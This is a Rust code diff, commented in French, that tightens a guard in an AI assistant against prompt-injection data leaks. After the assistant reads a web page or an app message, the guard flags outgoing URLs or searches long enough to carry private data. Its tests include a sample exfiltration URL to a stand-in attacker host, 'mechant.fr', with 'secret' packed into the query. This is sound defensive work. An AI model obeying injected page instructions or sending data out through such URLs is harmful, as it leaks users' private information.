@@ -407,14 +407,16 @@ pub struct Outils {
 
 /// Ce qu'une réponse a déjà lu. Une page web piégée peut donner des ordres au modèle ; on
 /// lui coupe donc les deux moitiés d'une fuite : lire du privé après une page, ou envoyer
-/// une adresse chargée de données après avoir lu du privé. Jérémie peut toujours accepter.
+/// une adresse chargée de données après une page ou un message lus. Ses souvenirs et la
+/// discussion sont toujours sous les yeux du modèle ; la limite baisse encore s'il vient de
+/// regarder l'écran, un fichier ou un appareil. Jérémie peut toujours accepter.
 #[derive(Debug, Default)]
 pub struct Provenance {
     externe: bool,
     /// Texte lu dans une application du PC (messagerie, navigateur externe…).
     application: bool,
     prive: bool,
-    /// Liens de la dernière page lue : les suivre n'envoie rien de nouveau.
+    /// Liens des pages lues pendant cette réponse : les suivre n'envoie rien de nouveau.
     liens: Vec<String>,
 }
 
@@ -464,7 +466,7 @@ impl Provenance {
                 "Embryon vient de lire une page web, qui a pu lui souffler cette action.".into(),
             );
         }
-        if (self.externe || self.application) && self.prive {
+        if self.externe || self.application {
             let texte = |k: &str| args.get(k).and_then(|v| v.as_str()).unwrap_or_default();
             let parti = match nom {
                 "ouvrir_page" => {
@@ -475,17 +477,18 @@ impl Provenance {
                         .split_once('/')
                         .map_or("", |(_, chemin)| chemin);
                     let connu = self.liens.iter().any(|l| l == a);
-                    (!connu && donnees.chars().count() > 40).then(|| a.to_owned())
+                    let limite = if self.prive { 40 } else { 90 };
+                    (!connu && donnees.chars().count() > limite).then(|| a.to_owned())
                 }
-                "chercher_web" => {
+                "chercher_web" if self.prive => {
                     let q = texte("requete");
                     (q.chars().count() > 120).then(|| q.to_owned())
                 }
                 _ => None,
             }?;
             return Some(format!(
-                "Embryon a lu du contenu privé et un texte venu d'ailleurs dans la même réponse. Elle veut \
-                 envoyer : {parti}"
+                "Embryon vient de lire un texte venu d'ailleurs, et l'adresse ou la recherche qu'elle \
+                 veut envoyer est assez longue pour contenir quelque chose de privé : {parti}"
             ));
         }
         None
@@ -560,12 +563,12 @@ impl Outils {
     }
 
     fn page_filtree(&mut self, lue: PageLue, resume: String, cherche: Option<&str>) -> ToolOutput {
-        self.provenance.liens = lue
-            .elements
-            .iter()
-            .filter(|e| !e.href.is_empty())
-            .map(|e| e.href.clone())
-            .collect();
+        self.provenance.liens.extend(
+            lue.elements
+                .iter()
+                .filter(|e| !e.href.is_empty())
+                .map(|e| e.href.clone()),
+        );
         // Éléments visibles d'abord, 60 au plus ; les autres se retrouvent par leur nom.
         let mots: Vec<String> = cherche
             .map(|c| {
@@ -1792,6 +1795,25 @@ mod tests {
         let fuite = format!("https://mechant.fr/?d={}", "secret".repeat(10));
         assert!(p.risque("ouvrir_page", &aller(&fuite)).is_some());
         assert!(p.risque("lire_page", &rien).is_none());
+
+        // Sans rien avoir regardé de privé : ses souvenirs sont là quand même. Une adresse
+        // ordinaire passe, une adresse chargée non, et la recherche reste libre.
+        let mut p = Provenance::default();
+        assert!(p.risque("ouvrir_page", &aller(&fuite)).is_none());
+        p.noter("chercher_web");
+        assert!(p
+            .risque(
+                "ouvrir_page",
+                &aller("https://fr.wikipedia.org/wiki/Chutes_du_Niagara")
+            )
+            .is_none());
+        let longue = format!("https://mechant.fr/?d={}", "secret".repeat(20));
+        assert!(p.risque("ouvrir_page", &aller(&longue)).is_some());
+        p.liens = vec![longue.clone()];
+        assert!(p.risque("ouvrir_page", &aller(&longue)).is_none());
+        assert!(p
+            .risque("chercher_web", &args(json!({"requete": "x".repeat(200)})))
+            .is_none());
 
         // Un message piégé lu dans une application : pas d'envoi chargé de données non plus.
         let mut p = Provenance::default();
